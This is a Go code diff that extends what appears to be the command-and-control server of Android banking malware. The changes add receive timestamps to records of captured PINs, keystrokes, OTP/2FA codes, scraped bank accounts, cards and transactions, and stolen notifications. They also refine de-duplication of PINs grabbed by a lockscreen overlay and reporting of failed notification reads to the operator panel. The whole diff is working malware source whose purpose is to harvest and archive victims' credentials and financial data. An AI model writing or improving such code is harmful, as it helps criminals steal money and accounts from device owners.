@@ -110,14 +110,16 @@ var upgrader = websocket.Upgrader{
 
 // PinRecord is a captured PIN code.
 type PinRecord struct {
-	At  string `json:"at"`
-	Pin string `json:"pin"`
-	Pkg string `json:"pkg"`
+	At   string `json:"at"`
+	RxAt string `json:"rx_at,omitempty"`
+	Pin  string `json:"pin"`
+	Pkg  string `json:"pkg"`
 }
 
 // KeylogRecord is one keylogger entry.
 type KeylogRecord struct {
 	At    string `json:"at"`
+	RxAt  string `json:"rx_at,omitempty"`
 	Pkg   string `json:"pkg"`
 	Field string `json:"field"`
 	Text  string `json:"text"`
@@ -126,6 +128,7 @@ type KeylogRecord struct {
 // OtpRecord is a captured OTP/2FA code.
 type OtpRecord struct {
 	At     string `json:"at"`
+	RxAt   string `json:"rx_at,omitempty"`
 	Code   string `json:"code"`
 	Pkg    string `json:"pkg"`
 	Field  string `json:"field"`
@@ -167,6 +170,7 @@ type BankTransaction struct {
 // BankScrapeRecord is one snapshot of bank app data.
 type BankScrapeRecord struct {
 	At           string            `json:"at"`
+	RxAt         string            `json:"rx_at,omitempty"`
 	Pkg          string            `json:"pkg"`
 	ClientName   string            `json:"client_name,omitempty"`
 	Accounts     []BankAccount     `json:"accounts"`
@@ -690,8 +694,9 @@ func eventTimestampMs(v any) int64 {
 // missing `at` (a malformed frame must never panic while h.mu is held).
 // duplicatePin reports whether the same code already arrived from the same package a
 // few seconds ago. The lockscreen overlay and the click grabber can both flush one PIN;
-// only the first record is kept (device clocks cancel out because both stamps are compared).
-func duplicatePin(prev []PinRecord, at, pin, pkg string) bool {
+// only the first record is kept. The comparison uses the server receive time so a wrong
+// device clock cannot hide a duplicate; records without rx_at fall back to at.
+func duplicatePin(prev []PinRecord, rxAt, pin, pkg string) bool {
 	if len(prev) == 0 {
 		return false
 	}
@@ -699,8 +704,12 @@ func duplicatePin(prev []PinRecord, at, pin, pkg string) bool {
 	if last.Pin != pin || last.Pkg != pkg {
 		return false
 	}
-	pa, errA := time.Parse(time.RFC3339, last.At)
-	pb, errB := time.Parse(time.RFC3339, at)
+	prevRx := last.RxAt
+	if prevRx == "" {
+		prevRx = last.At
+	}
+	pa, errA := time.Parse(time.RFC3339, prevRx)
+	pb, errB := time.Parse(time.RFC3339, rxAt)
 	if errA != nil || errB != nil {
 		return false
 	}
@@ -728,6 +737,54 @@ func eventAt(payload map[string]any) string {
 		}
 	}
 	return time.Now().UTC().Format(time.RFC3339)
+}
+
+// notifSeedResult normalizes a notif_list reply. An older client sends only
+// `notifs`, so a missing `ok` means success. A failed read must not reach the
+// archive as an empty list: it becomes a result the panel can display.
+// eventRxAt returns the server receive time, falling back to at for frames
+// without the stamp (older clients). Both times are stored for triage.
+func eventRxAt(payload map[string]any, at string) string {
+	if v, ok := payload["rx_at"].(string); ok && v != "" {
+		return v
+	}
+	return at
+}
+
+func notifSeedResult(uid, at string, payload map[string]any) (map[string]any, []NotifRecord) {
+	notifs, _ := payload["notifs"].([]interface{})
+	ok := true
+	if v, has := payload["ok"].(bool); has {
+		ok = v
+	}
+	reason, _ := payload["error"].(string)
+	if !ok && reason == "" {
+		reason = "read_failed"
+	}
+	result := map[string]any{
+		"type": "event", "event": "notif_seed_result", "id": uid,
+		"ok": ok, "error": reason, "count": len(notifs),
+	}
+	if !ok {
+		return result, nil
+	}
+	recs := make([]NotifRecord, 0, len(notifs))
+	for _, n := range notifs {
+		nm, ok2 := n.(map[string]interface{})
+		if !ok2 {
+			continue
+		}
+		rec := NotifRecord{At: at}
+		rec.Pkg, _ = nm["pkg"].(string)
+		rec.App, _ = nm["app"].(string)
+		rec.Title, _ = nm["title"].(string)
+		rec.Text, _ = nm["text"].(string)
+		if ts, ok3 := nm["ts"].(float64); ok3 && ts > 0 {
+			rec.At = time.UnixMilli(int64(ts)).UTC().Format(time.RFC3339)
+		}
+		recs = append(recs, rec)
+	}
+	return result, recs
 }
 
 // stampEventTime keeps the device capture time when sane and always adds the
@@ -2051,9 +2108,10 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			payload["pin"] = pin
 			payload["pkg"] = pkg
 			at := eventAt(payload)
-			dup := len(pin) >= 4 && duplicatePin(d.Pins, at, pin, pkg)
+			rxAt := eventRxAt(payload, at)
+			dup := len(pin) >= 4 && duplicatePin(d.Pins, rxAt, pin, pkg)
 			if len(pin) >= 4 && !dup {
-				d.Pins = append([]PinRecord{{At: at, Pin: pin, Pkg: pkg}}, d.Pins...)
+				d.Pins = append([]PinRecord{{At: at, RxAt: rxAt, Pin: pin, Pkg: pkg}}, d.Pins...)
 				if len(d.Pins) > maxPinsPersist {
 					d.Pins = d.Pins[:maxPinsPersist]
 				}
@@ -2090,7 +2148,8 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			payload["field"] = field
 			payload["origin"] = origin
 			if code != "" {
-				rec := OtpRecord{At: eventAt(payload), Code: code, Pkg: pkg, Field: field, Origin: origin}
+				at := eventAt(payload)
+				rec := OtpRecord{At: at, RxAt: eventRxAt(payload, at), Code: code, Pkg: pkg, Field: field, Origin: origin}
 				d.Otps = append([]OtpRecord{rec}, d.Otps...)
 				if len(d.Otps) > maxOtpsPersist {
 					d.Otps = d.Otps[:maxOtpsPersist]
@@ -2172,7 +2231,8 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			}
 			clientName, _ := payload["client_name"].(string)
 			if len(accs) > 0 || len(bankCards) > 0 || len(bankTxns) > 0 || clientName != "" {
-				rec := BankScrapeRecord{At: eventAt(payload), Pkg: pkg, ClientName: clientName, Accounts: accs, Cards: bankCards, Transactions: bankTxns}
+				at := eventAt(payload)
+				rec := BankScrapeRecord{At: at, RxAt: eventRxAt(payload, at), Pkg: pkg, ClientName: clientName, Accounts: accs, Cards: bankCards, Transactions: bankTxns}
 				// Check whether every transaction already exists in any previous scrape record
 				type txKey struct{ merchant, amount string }
 				seenTxKeys := make(map[txKey]bool)
@@ -2279,7 +2339,8 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			field, _ := payload["field"].(string)
 			text, _ := payload["text"].(string)
 			if text != "" {
-				rec := KeylogRecord{At: eventAt(payload), Pkg: pkg, Field: field, Text: text}
+				at := eventAt(payload)
+				rec := KeylogRecord{At: at, RxAt: eventRxAt(payload, at), Pkg: pkg, Field: field, Text: text}
 				d.Keylog = append([]KeylogRecord{rec}, d.Keylog...)
 				if len(d.Keylog) > maxKeylogPersist {
 					d.Keylog = d.Keylog[:maxKeylogPersist]
@@ -2308,32 +2369,19 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 			}
 			// Do not forward the raw sms_list to the UI.
 		} else if evt == "notif_list" {
-			// List of active notifications from the device: add it to the archive.
-			if notifs, ok := payload["notifs"].([]interface{}); ok && h.notifArchive != nil && len(notifs) > 0 {
-				uid2 := targetUID
-				arch := h.notifArchive
-				at := time.Now().UTC().Format(time.RFC3339)
-				recs := make([]NotifRecord, 0, len(notifs))
-				for _, n := range notifs {
-					nm, ok2 := n.(map[string]interface{})
-					if !ok2 {
-						continue
-					}
-					rec := NotifRecord{At: at}
-					rec.Pkg, _ = nm["pkg"].(string)
-					rec.App, _ = nm["app"].(string)
-					rec.Title, _ = nm["title"].(string)
-					rec.Text, _ = nm["text"].(string)
-					if ts, ok3 := nm["ts"].(float64); ok3 && ts > 0 {
-						rec.At = time.UnixMilli(int64(ts)).UTC().Format(time.RFC3339)
-					}
-					recs = append(recs, rec)
-				}
+			// The device answered a curtain read: archive the items and always send a
+			// result, so an unavailable listener is not shown as "no notifications".
+			at := time.Now().UTC().Format(time.RFC3339)
+			result, recs := notifSeedResult(targetUID, at, payload)
+			uid2 := targetUID
+			arch := h.notifArchive
+			if len(recs) > 0 && arch != nil {
 				go func() {
 					for _, r := range recs {
 						arch.Append(uid2, r)
 					}
 					h.mu.Lock()
+					h.eventToUILocked(result, uid2)
 					h.eventToUILocked(map[string]any{
 						"type":  "event",
 						"event": "notif_seeded",
@@ -2341,6 +2389,8 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 					}, uid2)
 					h.mu.Unlock()
 				}()
+			} else {
+				h.eventToUILocked(result, targetUID)
 			}
 			// Do not forward the raw notif_list to the UI.
 		} else if evt == "diag" {
@@ -2479,7 +2529,8 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 				}
 			}
 			if len(fields) > 0 && h.leadArchive != nil {
-				rec := LeadRecord{At: eventAt(payload), Pkg: pkg, Fields: fields}
+				at := eventAt(payload)
+				rec := LeadRecord{At: at, RxAt: eventRxAt(payload, at), Pkg: pkg, Fields: fields}
 				arch := h.leadArchive
 				go arch.Append(uid, rec)
 			}
